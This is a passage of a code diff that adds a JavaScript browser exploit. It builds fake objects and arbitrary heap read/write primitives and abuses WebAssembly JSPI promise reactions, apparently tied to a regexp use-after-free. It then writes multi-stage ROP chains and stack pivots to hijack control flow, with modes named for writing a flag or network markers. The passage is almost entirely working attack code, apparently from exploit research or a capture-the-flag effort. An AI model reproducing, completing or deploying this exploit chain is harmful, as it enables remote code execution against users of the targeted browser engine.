+        const stage1Chain = buildCageRspPivotChain(abs, secondStageBase);
+        latePivotChain = {chains: [
+          {label: "stage2-syswrite", pivot: secondStageBase, chain: built.chain, bytepack: true},
+          {label: "stage1-syswrite", pivot, chain: stage1Chain, bytepack: true},
+        ]};
+        raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+        return {
+          raw,
+          plan: {
+            ...plan,
+            entry: hex(raw[0]),
+            first: "late-two-stage-syswrite",
+            secondStageBase: hex(secondStageBase),
+            stage1Words: stage1Chain.length,
+            stage2Words: built.chain.length,
+            ...built.meta,
+          },
+        };
+      }
+      const built = buildSyscallWriteChain(abs, pivot);
+      latePivotChain = {pivot, chain: built.chain};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {raw, plan: {...plan, entry: hex(raw[0]), first: "late", ...built.meta}};
+    }
+
+    if (mode === "pltwrite") {
+      if (params.get("twostage") === "1") {
+        const secondStageBase = BigInt(ropElements) + argBig("pivotoff", "0x100");
+        const built = buildPltWriteChain(abs, secondStageBase);
+        const stage1Chain = buildCageRspPivotChain(abs, secondStageBase);
+        latePivotChain = {chains: [
+          {label: "stage2-pltwrite", pivot: secondStageBase, chain: built.chain, bytepack: true},
+          {label: "stage1-pltwrite", pivot, chain: stage1Chain, bytepack: true},
+        ]};
+        raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+        return {
+          raw,
+          plan: {
+            ...plan,
+            entry: hex(raw[0]),
+            first: "late-two-stage-pltwrite",
+            secondStageBase: hex(secondStageBase),
+            stage1Words: stage1Chain.length,
+            stage2Words: built.chain.length,
+            ...built.meta,
+          },
+        };
+      }
+      const built = buildPltWriteChain(abs, pivot);
+      latePivotChain = {pivot, chain: built.chain};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {raw, plan: {...plan, entry: hex(raw[0]), first: "late", ...built.meta}};
+    }
+
+    if (mode === "pltwrite9") {
+      const secondStageBase = BigInt(ropElements) + argBig("pivotoff", "0x100");
+      const dataBase = BigInt(ropElements) + argBig("dataoff", "0x300");
+      const built = buildPltWrite9Chains(abs, secondStageBase, dataBase);
+      const stage1Chain = buildCageRspPivotChain(abs, secondStageBase);
+      latePivotChain = {chains: [
+        {label: "data-pltwrite9", pivot: dataBase, chain: built.dataWords, bytepack: false},
+        {label: "stage2-pltwrite9", pivot: secondStageBase, chain: built.chain, bytepack: true},
+        {label: "stage1-pltwrite9", pivot, chain: stage1Chain, bytepack: true},
+      ]};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {
+        raw,
+        plan: {
+          ...plan,
+          entry: hex(raw[0]),
+          first: "late-three-chunk-pltwrite9",
+          secondStageBase: hex(secondStageBase),
+          dataBase: hex(dataBase),
+          stage1Words: stage1Chain.length,
+          stage2Words: built.chain.length,
+          dataWords: built.dataWords.length,
+          ...built.meta,
+        },
+      };
+    }
+
+    if (mode === "syswrite7") {
+      const setupBase = BigInt(ropElements) + argBig("pivotoff", "0x100");
+      const callBase = BigInt(ropElements) + argBig("calloff", "0x240");
+      const dataBase = BigInt(ropElements) + argBig("dataoff", "0x340");
+      const built = buildSysWrite7Chunks(abs, setupBase, callBase, dataBase);
+      const stage1Chain = buildCageRspPivotChain(abs, setupBase);
+      const callSpec = params.get("stablecall") === "1"
+        ? createStableChainSpec("call-syswrite7-stable", callBase, built.call)
+        : {label: "call-syswrite7", pivot: callBase, chain: built.call, bytepack: true};
+      latePivotChain = {chains: [
+        {label: "data-syswrite7", pivot: dataBase, chain: built.dataWords, bytepack: false},
+        callSpec,
+        {label: "setup-syswrite7", pivot: setupBase, chain: built.setup, bytepack: true},
+        {label: "stage1-syswrite7", pivot, chain: stage1Chain, bytepack: true},
+      ]};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {
+        raw,
+        plan: {
+          ...plan,
+          entry: hex(raw[0]),
+          first: "late-four-chunk-syswrite7",
+          setupBase: hex(setupBase),
+          callBase: hex(callBase),
+          dataBase: hex(dataBase),
+          stage1Words: stage1Chain.length,
+          ...built.meta,
+        },
+      };
+    }
+
+    if (mode === "pltflag") {
+      if (params.get("twostage") === "1") {
+        const secondStageBase = BigInt(ropElements) + argBig("pivotoff", "0x100");
+        const built = buildPltFlagChain(abs, secondStageBase);
+        const stage1Chain = buildCageRspPivotChain(abs, secondStageBase);
+        latePivotChain = {chains: [
+          {label: "stage2-pltflag", pivot: secondStageBase, chain: built.chain, bytepack: true},
+          {label: "stage1-pltflag", pivot, chain: stage1Chain, bytepack: true},
+        ]};
+        raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+        return {
+          raw,
+          plan: {
+            ...plan,
+            entry: hex(raw[0]),
+            first: "late-two-stage-pltflag",
+            secondStageBase: hex(secondStageBase),
+            stage1Words: stage1Chain.length,
+            stage2Words: built.chain.length,
+            ...built.meta,
+          },
+        };
+      }
+      const built = buildPltFlagChain(abs, pivot);
+      latePivotChain = {pivot, chain: built.chain};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {raw, plan: {...plan, entry: hex(raw[0]), first: "late", ...built.meta}};
+    }
+
+    if (mode === "netmark") {
+      const built = buildNetMarkerChain(abs, pivot);
+      latePivotChain = {pivot, chain: built.chain};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {raw, plan: {...plan, entry: hex(raw[0]), first: "late", ...built.meta}};
+    }
+
+    if (mode === "netflag") {
+      const built = buildNetFlagChain(abs, pivot);
+      latePivotChain = {pivot, chain: built.chain};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {raw, plan: {...plan, entry: hex(raw[0]), first: "late", ...built.meta}};
+    }
+
+    if (mode === "crashflag") {
+      const built = buildCrashFlagChain(abs, pivot);
+      latePivotChain = {pivot, chain: built.chain};
+      raw[0] = entryAbs(argBig("heapentryoff", "0x06a7f321"));
+      return {raw, plan: {...plan, entry: hex(raw[0]), first: "late", ...built.meta}};
+    }
+
+    if (mode === "stablegadgetprobe") {
+      const expectedIp = argBig("probecrash", "0x414243444546");
+      const built = buildWriteChain(abs);
+      const secondStageBase = stableSecondStageBase(defaultPivot, ropElements);
+      const stage1Chain = [abs(G.pop_rdx), argBig("popval", "0x100"), expectedIp];
+      if (params.get("stablepivotprobe") === "1") {
+        const stage2Chain = [expectedIp];
+        const pivotStage1 = buildStablePivotChain(abs, defaultPivot, secondStageBase);
+        const stage2Spec = createStableChainSpec("stage2-stable-pivot-probe", secondStageBase, stage2Chain);
+        latePivotChain = {chains: [
+          stage2Spec,
+          {label: "stage1-stable-pivot-probe", pivot: defaultPivot, chain: pivotStage1, bytepack: true},
+        ]};
+        raw[0] = entryPivotAbs(entryAbs);
+        return {
+          raw,
+          plan: {
+            ...plan,
+            entry: hex(raw[0]),
+            first: "stable-pivot-probe",
+            secondStageBase: hex(secondStageBase),
+            expectedIp: hex(expectedIp),
+            stage1Words: pivotStage1.length,
+            stage2Words: stage2Chain.length,
+            stage1Preview: pivotStage1.map(hex),
+            stableField: stage2Spec.stableField,
+            stableFieldLoc: hex(stage2Spec.fieldLoc),
+            stableEncoded: hex(stage2Spec.encoded),
+          },
+        };
+      }
+      if ((params.get("stabletarget") || "") === "default") {
+        const mainSpec = createStableChainSpec("main-stable-default", defaultPivot, stage1Chain);
+        latePivotChain = {chains: [mainSpec]};
+        raw[0] = entryPivotAbs(entryAbs);
+        return {
+          raw,
+          plan: {
+            ...plan,
+            entry: hex(raw[0]),
+            first: "stable-default-gadget-probe",
+            expectedIp: hex(expectedIp),
+            stage1Words: stage1Chain.length,
+            stableField: mainSpec.stableField,
+            stableFieldLoc: hex(mainSpec.fieldLoc),
+            stableEncoded: hex(mainSpec.encoded),
+            stage1Preview: stage1Chain.map(hex),
+          },
+        };
+      }
+      const stage2Spec = createStableChainSpec("stage2-stable", secondStageBase, built.chain);
+      latePivotChain = {chains: [
+        stage2Spec,
+        {label: "stage1-direct-probe", pivot: defaultPivot, chain: stage1Chain, bytepack: true},
+      ]};
+      raw[0] = entryPivotAbs(entryAbs);
+      return {
+        raw,
+        plan: {
+          ...plan,
+          entry: hex(raw[0]),
+          first: "stable-gadget-probe",
+          secondStageBase: hex(secondStageBase),
+          expectedIp: hex(expectedIp),
+          stage1Words: stage1Chain.length,
+          stage2Words: built.chain.length,
+          stableField: stage2Spec.stableField,
+          stableFieldLoc: hex(stage2Spec.fieldLoc),
+          stableEncoded: hex(stage2Spec.encoded),
+          stage1Preview: stage1Chain.map(hex),
+          ...built.meta,
+        },
+      };
+    }
+
+    if (mode === "stablemarker" || mode === "stableflag") {
+      const stableFlagPayload = mode === "stableflag" || params.get("syscall") === "1";
+      const secondStageBase = stableSecondStageBase(defaultPivot, ropElements);
+      const stableChainPivot = (params.get("stabletarget") || "") === "default"
+        ? defaultPivot
+        : secondStageBase;
+      const built = stableFlagPayload
+        ? (params.get("syscall") === "1" ? buildFlagSyscallChain(abs, stableChainPivot) : buildFlagChain(abs))
+        : buildWriteChain(abs);
+      if ((params.get("stabletarget") || "") === "default") {
+        const mainSpec = createStableChainSpec("main-stable-default", defaultPivot, built.chain);
+        latePivotChain = {chains: [mainSpec]};
+        raw[0] = entryPivotAbs(entryAbs);
+        return {
+          raw,
+          plan: {
+            ...plan,
+            entry: hex(raw[0]),
+            first: "stable-default",
+            stageWords: built.chain.length,
+            stableField: mainSpec.stableField,
+            stableFieldLoc: hex(mainSpec.fieldLoc),
+            stableEncoded: hex(mainSpec.encoded),
+            ...built.meta,
+          },
+        };
+      }
+      const stage1Chain = buildStablePivotChain(abs, defaultPivot, secondStageBase);
+      const stage2Spec = createStableChainSpec("stage2-stable", secondStageBase, built.chain);
+      latePivotChain = {chains: [
+        stage2Spec,
+        {label: "stage1-default-pivot", pivot: defaultPivot, chain: stage1Chain, bytepack: true},
+      ]};
+      raw[0] = entryPivotAbs(entryAbs);
+      return {
+        raw,
+        plan: {
+          ...plan,
+          entry: hex(raw[0]),
+          first: "stable-two-stage",
+          secondStageBase: hex(secondStageBase),
+          stage1Words: stage1Chain.length,
+          stage2Words: built.chain.length,
+          stableField: stage2Spec.stableField,
+          stableFieldLoc: hex(stage2Spec.fieldLoc),
+          stableEncoded: hex(stage2Spec.encoded),
+          stage1Preview: stage1Chain.map(hex),
+          ...built.meta,
+        },
+      };
+    }
+
+    if (mode === "rdiflag") {
+      const built = buildFlagChain(abs);
+      const rdiPivot = params.has("rdipivot")
+        ? argBig("rdipivot", "0")
+        : BigInt(ra.p_ptr);
+      latePivotChain = {pivot: rdiPivot, chain: built.chain};
+      raw[0] = entryAbs(G.push_rdi_pop_rsp);
+      return {
+        raw,
+        plan: {
+          ...plan,
+          pivotKind: params.has("rdipivot") ? "rdipivot" : "ra_promise",
+          pivot: hex(rdiPivot),
+          entry: hex(raw[0]),
+          first: "late",
+          ...built.meta,
+        },
+      };
+    }
+
+    if (mode === "rsiflag") {
+      const built = buildFlagChain(abs);
+      const rsiPivot = argBig("rsipivot", "0x01026351");
+      latePivotChain = {pivot: rsiPivot, chain: built.chain};
+      raw[0] = entryAbs(G.lea_rsp_rsi);
+      return {
+        raw,
+        plan: {
+          ...plan,
+          pivotKind: "rsipivot",
+          pivot: hex(rsiPivot),
+          entry: hex(raw[0]),
+          first: "late",
+          ...built.meta,
+        },
+      };
+    }
+
+    if (mode === "rcxflag") {
+      const built = buildFlagChain(abs);
+      const rcxPivot = argBig("rcxpivot", "0x01026351");
+      latePivotChain = {pivot: rcxPivot, chain: built.chain};
+      raw[0] = entryAbs(G.push_rcx_pop_rsp);
+      return {
+        raw,
+        plan: {
+          ...plan,
+          pivotKind: "rcxpivot",
+          pivot: hex(rcxPivot),
+          entry: hex(raw[0]),
+          first: "late",
+          ...built.meta,
+        },
+      };
+    }
+
+    throw new Error("unknown mode " + mode);
+  }
+
+  function get_resume(p) {
+    const p_ptr = addr_of(p);
+    const reaction = read_tagged(p_ptr, promiseReactionsOffset);
+    const handler = read_tagged(reaction, fulfillHandlerOffset);
+    const slots = [];
+    for (const off of [0x08, 0x0c, 0x10, 0x14, 0x18]) {
+      slots.push({off: hex(off), value: hex(read_tagged(reaction, off))});
+    }
+    return {p_ptr, reaction, handler, fn: fake_obj(handler), slots};
+  }
+
+  const bbBytes = new Uint8Array([
+    0,97,115,109,1,0,0,0,1,7,2,96,0,0,96,0,0,2,7,1,1,109,1,115,0,0,
+    3,2,1,1,7,5,1,1,102,0,1,10,8,1,6,0,16,0,16,0,11,0,11,4,110,
+    97,109,101,1,4,1,1,1,102
+  ]);
+  const abBytes = new Uint8Array([
+    0,97,115,109,1,0,0,0,1,23,6,96,0,1,111,96,1,111,0,96,1,111,0,96,
+    0,0,96,0,0,96,1,111,0,2,25,4,1,109,1,115,0,0,1,109,1,105,0,1,
+    1,109,1,119,0,2,1,109,1,116,0,3,3,3,2,4,5,7,12,2,1,102,0,4,
+    4,119,97,114,109,0,5,10,17,2,8,0,16,0,16,1,16,3,11,6,0,32,0,
+    16,2,11,0,17,4,110,97,109,101,1,10,2,4,1,102,5,4,119,97,114,109
+  ]);
+
+  let bp = [];
+  function bsuspend() {
+    const p = new Promise(() => {});
+    bp.push(p);
+    return p;
+  }
+  const bi = new WebAssembly.Instance(new WebAssembly.Module(bbBytes), {
+    m: {s: new WebAssembly.Suspending(bsuspend)}
+  });
+  WebAssembly.promising(bi.exports.f)();
+  const rb = get_resume(bp[0]);
+
+  let ap = [];
+  function asuspend() {
+    const p = new Promise(() => {});
+    ap.push(p);
+    return p;
+  }
+  let carrier;
+  let armed = false;
+  let sinkCount = 0;
+  function installLatePivotChain() {
+    if (latePivotChain === null) return false;
+    const chains = latePivotChain.chains || [latePivotChain];
+    latePivotProof = [];
+    for (const chainSpec of chains) {
+      const doBytepack = chainSpec.bytepack === undefined
+        ? params.get("bytepack") === "1"
+        : !!chainSpec.bytepack;
+      fastReport("REGEXP_UAF_LATEPIVOT_BEGIN", {
+        label: chainSpec.label || "main",
+        pivot: hex(chainSpec.pivot),
+        chainWords: chainSpec.chain.length,
+        bytepack: doBytepack,
+        stable: !!chainSpec.stable,
+        ropStyle,
+        writelimit: params.get("writelimit"),
+      });
+      let stableInfo = null;
+      if (chainSpec.stable) {
+        stableInfo = writeStableRawChain(chainSpec);
+      } else if (doBytepack) {
+        writeUnalignedRetChain(chainSpec.pivot, chainSpec.chain, chainSpec.limit);
+      } else {
+        writeChain(chainSpec.pivot, chainSpec.chain, chainSpec.limit);
+      }
+      if (params.get("noproof") === "1") continue;
+      const proofCount = Math.max(4, Math.min(chainSpec.chain.length, arg("proofn", 4)));
+      const proof = stableInfo ? stableInfo.proof : chainSpec.chain.slice(0, proofCount).map((_, i) => {
+        return hex(heap_read(ropLocation(chainSpec.pivot, i)));
+      });
+      latePivotProof.push({label: chainSpec.label || "main", pivot: hex(chainSpec.pivot), proof, stableInfo});
+      fastReport("REGEXP_UAF_LATEPIVOT_PROOF", {
+        label: chainSpec.label || "main",
+        pivot: hex(chainSpec.pivot),
+        proof,
+        stableInfo,
+      });
+    }
+    latePivotChain = null;
+    return true;
+  }
+  function callResumeWithArgs(fn, recv, args) {
+    switch (args.length) {
+      case 0: return fn.call(recv);
+      case 1: return fn.call(recv, args[0]);
+      case 2: return fn.call(recv, args[0], args[1]);
+      case 3: return fn.call(recv, args[0], args[1], args[2]);
+      case 4: return fn.call(recv, args[0], args[1], args[2], args[3]);
+      case 5: return fn.call(recv, args[0], args[1], args[2], args[3], args[4]);
+      case 6: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5]);
+      case 7: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5], args[6]);
+      case 8: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5], args[6], args[7]);
+      case 9: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5], args[6], args[7], args[8]);
+      case 10: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5], args[6], args[7], args[8], args[9]);
+      case 11: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5], args[6], args[7], args[8], args[9], args[10]);
+      default: return fn.call(recv, args[0], args[1], args[2], args[3], args[4], args[5], args[6], args[7], args[8], args[9], args[10], args[11]);
+    }
+  }
+  function sink(x) {
+    if (!armed) return;
+    sinkCount++;
+    if (params.get("prewrite") === "1") installLatePivotChain();
+    if (params.get("skipprime") !== "1") rb.fn();
+    installLatePivotChain();
+    if (params.get("latewriteonly") === "1") return;
+    if (mode === "slotprobe") {
+      const safe = 1.1;
+      switch (arg("slotidx", 0)) {
+        case 0: rb.fn.call(carrier, x, safe, safe, safe, safe, safe, safe, safe, safe); break;
+        case 1: rb.fn.call(carrier, safe, x, safe, safe, safe, safe, safe, safe, safe); break;
+        case 2: rb.fn.call(carrier, safe, safe, x, safe, safe, safe, safe, safe, safe); break;
+        case 3: rb.fn.call(carrier, safe, safe, safe, x, safe, safe, safe, safe, safe); break;
+        case 4: rb.fn.call(carrier, safe, safe, safe, safe, x, safe, safe, safe, safe); break;
+        case 5: rb.fn.call(carrier, safe, safe, safe, safe, safe, x, safe, safe, safe); break;
+        case 6: rb.fn.call(carrier, safe, safe, safe, safe, safe, safe, x, safe, safe); break;
+        case 7: rb.fn.call(carrier, safe, safe, safe, safe, safe, safe, safe, x, safe); break;
+        default: rb.fn.call(carrier, safe, safe, safe, safe, safe, safe, safe, safe, x); break;
+      }
+    } else if (resumeCallArgs) {
+      callResumeWithArgs(rb.fn, carrier, resumeCallArgs);
+    } else {
+      rb.fn.call(carrier, x, x, x, x, x, x, x, x, x);
+    }
+  }
+  function warmSink(x) {}
+  const ai = new WebAssembly.Instance(new WebAssembly.Module(abBytes), {m: {
+    s: new WebAssembly.Suspending(asuspend),
+    i: sink,
+    w: warmSink,
+    t: new WebAssembly.Suspending(asuspend),
+  }}).exports;
+  const safe = {safe: true};
+  for (let i = 0; i < 1001; ++i) ai.warm(safe);
+  armed = true;
+
+  WebAssembly.promising(ai.f)();
+  const ra = get_resume(ap[0]);
+
+  function stage(f, bad, values) {
+    const x = values[0];
+    const x1 = values.length > 1 ? values[1] : 0;
+    const x2 = values.length > 2 ? values[2] : 0;
+    const x3 = values.length > 3 ? values[3] : 0;
+    const x4 = values.length > 4 ? values[4] : 0;
+    const x5 = values.length > 5 ? values[5] : 0;
+    const x6 = values.length > 6 ? values[6] : 0;
+    const x7 = values.length > 7 ? values[7] : 0;
+    if (bad) {
+      if (params.get("badargs") === "1") {
+        f(x, x1, x2, x3, x4, x5, x6, x7);
+      } else {
+        f();
+      }
+    } else {
+      f(1);
+    }
+    if (values.length > 1) window.__leanKeep = [x1, x2, x3, x4, x5, x6, x7];
+    return x;
+  }
+  function a(x) {} function b(x) {} function c(x) {}
+  function d(x) {} function e(x) {}
+  const targets = [a, b, c, d, e];
+  const benign = new Float64Array(1);
+  for (let i = 0; i < stageWarm; ++i) stage(targets[i % 5], !!(i & 1), benign);
+  stage(a, false, benign);
+
+  const backing = new Array(128).fill(1.1);
+  const backingAddr = addr_of(backing);
+  const elements = read_tagged(backingAddr, elementsOffset);
+  carrier = fake_obj(elements);
+  heap_write(elements, rop0);
+  heap_write(elements + 8n, rop1);
+  heap_write(elements + 16n, rop2);
+
+  const ropBacking = new Array(256).fill(2.2);
+  const ropBackingAddr = addr_of(ropBacking);
+  ropElements = read_tagged(ropBackingAddr, elementsOffset);
+  window.__leanRopKeep = ropBacking;
+
+  const before = {
+    hasJSPI: {promising: typeof WebAssembly.promising, Suspending: typeof WebAssembly.Suspending},
+    resumeB: {promise: hex(rb.p_ptr), reaction: hex(rb.reaction), handler: hex(rb.handler), type: typeof rb.fn, slots: rb.slots},
+    resumeA: {promise: hex(ra.p_ptr), reaction: hex(ra.reaction), handler: hex(ra.handler), type: typeof ra.fn, slots: ra.slots},
+    backing: hex(backingAddr),
+    elements: hex(elements),
+    ropBacking: hex(ropBackingAddr),
+    ropElements: hex(ropElements),
+    raw0: hex(heap_read(elements)),
+    raw8: hex(heap_read(elements + 8n)),
+    raw16: hex(heap_read(elements + 16n)),
+    entry: hex(entry),
+    stageWarm,
+  };
+
+  if (mode === "jspiinfo" || mode === "leaninfo") {
+    await report("REGEXP_UAF_LEAN_JSPI_INFO", before);
+    return;
+  }
+
+  if (mode === "stableprobe") {
+    runStableWriterProbe(before, elements);
+    return;
+  }
+
+  if (mode === "stablebaseprobe") {
+    runStableBaseProbe(before);
+    return;
+  }
+
+  const trigger = makeTrigger(rb, ra);
+  const values = new Float64Array(trigger.raw.buffer);
+  if (mode === "callmap") {
+    resumeCallArgs = Array.from(values);
+    window.__leanCallArgsKeep = [trigger.raw, values, resumeCallArgs];
+  }
+  await report("REGEXP_UAF_LEAN_JSPI_TRIGGER_READY", {...before, triggerPlan: trigger.plan});
+  try {
+    stage(ra.fn, true, values);
+    await report("REGEXP_UAF_LEAN_JSPI_TRIGGER_SURVIVED", {...before, sinkCount, latePivotProof});
+  } catch (error) {
+    await report("REGEXP_UAF_LEAN_JSPI_TRIGGER_THROW", {
+      ...before,
+      sinkCount,
+      latePivotProof,
+      error: String(error && error.stack || error),
+    });
+  }
+})().catch((error) => {
+  window.__regexpMiniCtx.report("REGEXP_UAF_LEAN_TOPLEVEL_ERROR", {
+    error: String(error && error.stack || error),
+  });
+});
